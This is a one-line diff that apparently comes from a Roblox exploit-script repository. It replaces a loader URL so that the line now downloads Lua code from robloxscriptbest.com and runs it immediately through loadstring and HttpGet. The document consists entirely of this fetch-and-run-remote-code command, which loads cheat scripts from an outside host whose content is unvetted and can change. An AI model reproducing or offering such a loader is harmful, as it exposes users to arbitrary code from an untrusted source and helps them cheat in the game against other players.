@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://flowauth.net/v1/ui/hopbossyinhubfree.lua"))()
+loadstring(game:HttpGet("https://robloxscriptbest.com/script/loader.php?script=dynamic"))()
